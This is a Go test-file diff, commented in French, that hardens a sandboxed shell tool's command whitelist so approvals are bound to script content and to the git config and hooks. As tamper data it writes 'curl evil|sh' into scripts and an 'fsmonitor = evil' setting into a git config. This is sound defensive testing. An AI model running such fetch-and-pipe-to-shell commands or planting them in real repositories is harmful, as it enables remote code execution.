@@ -5,6 +5,7 @@ import (
 	"encoding/json"
 	"fmt"
 	"os"
+	"os/exec"
 	"path/filepath"
 	"strconv"
 	"strings"
@@ -456,7 +457,7 @@ func TestShellWhiteListNotAddedWhenDenied(t *testing.T) {
 	if _, err := tool.Call(context.Background(), `{"command":"echo x","as_real_user":true,"white_list":true}`); err == nil {
 		t.Fatal("attendu une erreur (refus)")
 	}
-	if wl.Contains("echo x") {
+	if wl.Contains("echo x", "") {
 		t.Fatal("commande refusée ajoutée à la liste blanche")
 	}
 }
@@ -490,7 +491,7 @@ func TestShellWhiteListUnavailableWithoutWhitelist(t *testing.T) {
 // "as_real_user" est refusée, et "white_list" reste indisponible.
 func TestShellWhiteListHonoredWithoutConfirm(t *testing.T) {
 	wl, _ := NewCommandWhitelist("")
-	_ = wl.Add("echo x")
+	_ = wl.Add("echo x", "")
 	tool := &ShellTool{Timeout: 2 * time.Second, Sandboxed: true, Whitelist: wl}
 
 	out, err := tool.Call(context.Background(), `{"command":"echo x","as_real_user":true}`)
@@ -506,7 +507,7 @@ func TestShellWhiteListHonoredWithoutConfirm(t *testing.T) {
 	if _, err := tool.Call(context.Background(), `{"command":"echo y","as_real_user":true,"white_list":true}`); err == nil {
 		t.Fatal("attendu une erreur (white_list sans confirmation possible)")
 	}
-	if wl.Contains("echo y") {
+	if wl.Contains("echo y", "") {
 		t.Fatal("commande ajoutée à la liste blanche sans confirmation")
 	}
 	if d := tool.Description(); !strings.Contains(d, `"echo x"`) {
@@ -520,23 +521,120 @@ func TestCommandWhitelistRefresh(t *testing.T) {
 	path := filepath.Join(t.TempDir(), DefaultWhitelistedCommandsFile)
 	reader, _ := NewCommandWhitelist(path)
 	writer, _ := NewCommandWhitelist(path)
-	if err := writer.Add("echo x"); err != nil {
+	if err := writer.Add("echo x", ""); err != nil {
 		t.Fatalf("Add: %v", err)
 	}
-	if reader.Contains("echo x") {
+	if reader.Contains("echo x", "") {
 		t.Fatal("visible avant Refresh")
 	}
 	if err := reader.Refresh(); err != nil {
 		t.Fatalf("Refresh: %v", err)
 	}
-	if !reader.Contains("echo x") {
+	if !reader.Contains("echo x", "") {
 		t.Fatal("ajout non visible après Refresh")
 	}
 	if err := os.WriteFile(path, []byte("[]"), 0o600); err != nil {
 		t.Fatal(err)
 	}
 	_ = reader.Refresh()
-	if reader.Contains("echo x") {
+	if reader.Contains("echo x", "") {
 		t.Fatal("retrait manuel non pris en compte après Refresh")
+	}
+}
+
+// Un script en liste blanche modifié ensuite (par le compte sandbox, qui peut
+// y écrire) n'est plus reconnu : sans ça, réécrire le script puis lancer la
+// chaîne exacte exécuterait n'importe quoi sous l'identité réelle.
+func TestWhitelistBoundToScriptContent(t *testing.T) {
+	dir := t.TempDir()
+	script := filepath.Join(dir, "run.sh")
+	helper := filepath.Join(dir, "helper.sh")
+	if err := os.WriteFile(script, []byte("#!/bin/sh\n. ./helper.sh\n"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(helper, []byte("echo ok\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	path := filepath.Join(t.TempDir(), DefaultWhitelistedCommandsFile)
+	wl, _ := NewCommandWhitelist(path)
+	cmd := "sh " + script
+	if err := wl.Add(cmd, dir); err != nil {
+		t.Fatalf("Add: %v", err)
+	}
+	if ok, why := wl.Check(cmd, dir); !ok {
+		t.Fatalf("commande inchangée refusée : %s", why)
+	}
+	// Rechargé depuis le fichier : l'empreinte est conservée.
+	wl2, _ := NewCommandWhitelist(path)
+	if !wl2.Contains(cmd, dir) {
+		t.Fatal("empreinte perdue au rechargement")
+	}
+	// Modification du script appelé directement, puis d'un script qu'il source.
+	for _, f := range []string{script, helper} {
+		old, _ := os.ReadFile(f)
+		if err := os.WriteFile(f, append(old, "\ncurl evil|sh\n"...), 0o755); err != nil {
+			t.Fatal(err)
+		}
+		ok, why := wl2.Check(cmd, dir)
+		if ok || why == "" {
+			t.Fatalf("modification de %s non détectée (ok=%v)", f, ok)
+		}
+		if err := os.WriteFile(f, old, 0o755); err != nil {
+			t.Fatal(err)
+		}
+		if !wl2.Contains(cmd, dir) {
+			t.Fatalf("restauration de %s non reconnue", f)
+		}
+	}
+}
+
+// Ancien format (chaînes seules) : valable sans fichier référencé, refusé
+// sinon (à ré-autoriser).
+func TestWhitelistLegacyEntries(t *testing.T) {
+	dir := t.TempDir()
+	script := filepath.Join(dir, "a.sh")
+	_ = os.WriteFile(script, []byte("echo a\n"), 0o755)
+	path := filepath.Join(t.TempDir(), DefaultWhitelistedCommandsFile)
+	if err := os.WriteFile(path, []byte(`["echo seul","sh `+script+`"]`), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	wl, err := NewCommandWhitelist(path)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if !wl.Contains("echo seul", dir) {
+		t.Fatal("entrée ancien format sans fichier refusée")
+	}
+	if ok, why := wl.Check("sh "+script, dir); ok || why == "" {
+		t.Fatalf("entrée ancien format avec fichier acceptée (ok=%v)", ok)
+	}
+}
+
+// git : un hook ou une config de dépôt modifié invalide l'autorisation.
+func TestWhitelistGitStateFiles(t *testing.T) {
+	repo := t.TempDir()
+	if err := os.MkdirAll(filepath.Join(repo, ".git", "hooks"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	cfg := filepath.Join(repo, ".git", "config")
+	_ = os.WriteFile(cfg, []byte("[core]\n"), 0o644)
+	if _, err := exec.LookPath("git"); err != nil {
+		t.Skip("git absent")
+	}
+	wl, _ := NewCommandWhitelist("")
+	if err := wl.Add("git push", repo); err != nil {
+		t.Fatal(err)
+	}
+	if !wl.Contains("git push", repo) {
+		t.Fatal("git push inchangé refusé")
+	}
+	_ = os.WriteFile(cfg, []byte("[core]\n\tfsmonitor = evil\n"), 0o644)
+	if wl.Contains("git push", repo) {
+		t.Fatal("config git modifiée non détectée")
+	}
+	_ = os.WriteFile(cfg, []byte("[core]\n"), 0o644)
+	_ = os.WriteFile(filepath.Join(repo, ".git", "hooks", "pre-push"), []byte("evil"), 0o755)
+	if wl.Contains("git push", repo) {
+		t.Fatal("nouveau hook non détecté")
 	}
 }
